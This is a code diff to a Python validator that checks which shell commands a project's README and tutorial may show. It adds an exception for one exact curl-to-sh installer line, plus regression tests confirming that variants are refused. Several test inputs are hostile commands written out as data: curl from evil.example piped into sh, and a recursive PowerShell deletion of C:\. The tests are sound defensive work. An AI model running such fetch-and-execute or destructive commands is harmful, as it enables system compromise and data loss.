@@ -60,17 +60,26 @@ substitution can hide an arbitrary command inside an argument to an
 otherwise-allowed one, and no piece of this corpus's real command blocks
 ever needs it.
 
-**No script this repository wrote is excused.** `tools/headwater-bootstrap.sh`
-was, as a curl piped into a bare shell, until `headwater taxonomy vendor`
-fetched a location itself (#1063). A page that still pipes that script, or
-any other, into a shell now reports both pieces.
+**One script this repository wrote is excused, as one exact line.**
+`curl -fsSL https://headwater.tools/install.sh | sh` passes, as a pipeline of
+those two pieces and nothing else. The install script is a declared member of
+the consumer surface, and the owner ruled on 2026-12-24 that the README may
+state the line the install page carries (#2620, and the amendment of 2026-12-25
+in HW-DR-0077). The two pieces are decided together, where the pipeline is
+whole: the `curl` with no `sh` after it, the `sh` with any other input, another
+host, another shell, an argument, an option or a third piece reports every
+piece as before. The line is not the release download, so `cargo` does not
+pass after it. `tools/headwater-bootstrap.sh` was excused too, as a curl piped
+into a bare shell, until `headwater taxonomy vendor` fetched a location itself
+(#1063). A page that still pipes that script, or any other but the one above,
+into a shell reports both pieces.
 
 **Which blocks are commands is knowledge this script borrows rather than
 re-derives.** `README.md` has no output blocks at all — every one of its
 fenced blocks is a command block, so every block there is checked. The tutorial states
 its own convention in *Before you start*: "A block is a command or it is
-output, and the two look the same" — nothing marks the difference except
-which order the page tells it in, so `drive.py`'s `COMMAND_BLOCK_INDICES`,
+output", with the command first — nothing in the source marks the difference
+except which order the page tells it in, so `drive.py`'s `COMMAND_BLOCK_INDICES`,
 which `main()` now checks against what it actually ran before it exits, is
 the one place that ordering is recorded, and this script imports it rather
 than guessing a second time.
@@ -94,7 +103,7 @@ TUTORIAL = drive.DOC
 # itself, with no subcommand restriction: `git` (init, add, commit,
 # checkout, clone, and a future `config`), `mkdir`/`cd` (scaffolding a fresh
 # repository), `printf` (writing the seed document), `rm` (removing it
-# again in step 8). `cargo` is handled separately, by subcommand.
+# again in step 6). `cargo` is handled separately, by subcommand.
 # The piece `_pieces` yields in place of the rest of a block once a line
 # ends inside a quote, a pair of backticks, a `$(` or a `${`, or closes one with
 # the wrong `)` or `}`. The line number, counted from 1, follows it.
@@ -541,9 +550,27 @@ def check_piece(piece, cargo_allowed=False, upstream=()):
     return tokens[0] in ALLOWED_LEADING_WORDS
 
 
+# The one pipe into a shell that passes: the line the install page carries
+# (#2620). Each piece is compared whole, so no option, operand or redirect
+# passes with it.
+INSTALL_PIPELINE = ('curl -fsSL https://headwater.tools/install.sh', 'sh')
+
+
+def is_install_pipeline(pipeline):
+    """Whether a whole pipeline is the one-line installer: two pieces, each
+    equal to its half of `INSTALL_PIPELINE` once the spaces around it are
+    gone. It is decided here and not in `check_piece`, which sees one piece
+    and what feeds it, never what reads it: a `curl` of the script that pipes
+    into nothing must not pass."""
+    return tuple(piece.strip() for piece in pipeline) == INSTALL_PIPELINE
+
+
 def _piped_pieces(block):
     """Every piece of every line of a command block, one line at a time,
     each with the list of pieces that come before it in its own pipeline.
+    The pieces of a pipeline that `is_install_pipeline` accepts are yielded
+    with `INSTALL_PIPELINE` in place of that list, which no pipeline of this
+    function yields otherwise, because a list is never equal to a tuple.
 
     A line that ends inside a quote, a pair of backticks, a `$(` or a `${` joins
     nothing (#1135). Its pieces are yielded, then one `UNREADABLE` piece that
@@ -558,8 +585,9 @@ def _piped_pieces(block):
             continue
         for segment in split_chain(stripped):
             pipeline = split_pipe(segment)
+            excused = is_install_pipeline(pipeline)
             for i, piece in enumerate(pipeline):
-                yield piece, pipeline[:i]
+                yield piece, (INSTALL_PIPELINE if excused else pipeline[:i])
         if _scan(stripped, lambda _t, _i: 0)[1]:
             yield UNREADABLE + str(number), []
             return
@@ -574,7 +602,8 @@ def _pieces(block):
 def undeclared_pieces(block, cargo_allowed=False):
     """Every piece of every line of a command block that is not allowed."""
     return [p for p, upstream in _piped_pieces(block)
-            if not check_piece(p, cargo_allowed, upstream)]
+            if upstream is not INSTALL_PIPELINE
+            and not check_piece(p, cargo_allowed, upstream)]
 
 
 def undeclared_in_document(blocks, cargo_may_follow_download):
@@ -1192,6 +1221,11 @@ def readme_failures(readme_text):
     return len(readme_all), failures
 
 
+def _readme_fence(commands):
+    """A paragraph and one fence of `commands`, as a README states them."""
+    return 'Install it.\n\n```\n' + commands + '\n```\n\n'
+
+
 # A README read through `readme_failures`, the path `main` takes, so a check
 # that splits the fences but never reads the PowerShell ones is caught here and
 # not only by the cases above that call `undeclared_powershell` directly.
@@ -1200,6 +1234,58 @@ README_REGRESSION_CASES = [
      'Install it.\n\n```powershell\nRemove-Item -Recurse C:\\\n```\n', 1),
     ('a README PowerShell fence of the five cmdlets passes through main\'s path',
      'Install it.\n\n```powershell\nNew-Item -ItemType Directory -Force -Path x\n```\n', 0),
+    # The one-line installer (#2620, HW-DR-0077 amendment of 2026-12-25). The
+    # first case is the line the install page carries. Every other case is a
+    # neighbor of it, and each stays refused: the arm passes one pipeline of two
+    # pieces and no other pipe into a shell.
+    ('the one-line installer, exactly as the install page carries it, passes',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh'), 0),
+    ('the same pipe from another host is refused, both pieces',
+     _readme_fence('curl -fsSL https://evil.example/install.sh | sh'), 2),
+    ('the install script from raw.githubusercontent.com is refused, both pieces',
+     _readme_fence('curl -fsSL https://raw.githubusercontent.com/headwater-ai/headwater/main/site/install.sh | sh'), 2),
+    ('the install script piped into sh with a variable set before it is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | HEADWATER_VERSION=v0.18.0 sh'), 2),
+    ('the install script over http is refused, both pieces',
+     _readme_fence('curl -fsSL http://headwater.tools/install.sh | sh'), 2),
+    ('another script of the same host piped into sh is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.bash | sh'), 2),
+    ('the install script piped into bash is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | bash'), 2),
+    ('the install script piped into sudo sh is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sudo sh'), 2),
+    ('the install script piped into sh with arguments is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh -s -- --anything'), 2),
+    ('a bare fetch of the install script is refused: it is not the release download',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh'), 1),
+    ('sh alone is refused',
+     _readme_fence('sh'), 1),
+    ('sh with a script operand is refused',
+     _readme_fence('sh install.sh'), 1),
+    ('the one-line installer with a third piece is refused, all three pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh | tee log'), 3),
+    ('the one-line installer behind a first piece is refused, its two pieces',
+     _readme_fence('printf x | curl -fsSL https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with -o is refused, both pieces',
+     _readme_fence('curl -fsSL -o x https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with a long option is refused, both pieces',
+     _readme_fence('curl -fsSL --insecure https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with other short options is refused, both pieces',
+     _readme_fence('curl -fsSLk https://headwater.tools/install.sh | sh'), 2),
+    ('the install curl with a second URL is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh https://evil.example/x | sh'), 2),
+    ('the one-line installer whose sh is redirected is refused, both pieces',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh > log'), 2),
+    ('a command chained onto the one-line installer is refused, and the installer is not',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh && npm install'), 1),
+    ('the one-line installer is not the release download, so cargo after it is refused',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh')
+     + _readme_fence('cargo install --locked headwater-cli'), 1),
+    ('cargo after the release download still passes when the one-line installer leads',
+     _readme_fence('curl -fsSL https://headwater.tools/install.sh | sh')
+     + _readme_fence('curl -fsSLO https://github.com/headwater-ai/headwater/releases/download/'
+                     'v0.18.0/headwater-v0.18.0-x86_64-unknown-linux-musl.tar.gz')
+     + _readme_fence('cargo install --locked headwater-cli'), 0),
 ]
 
 
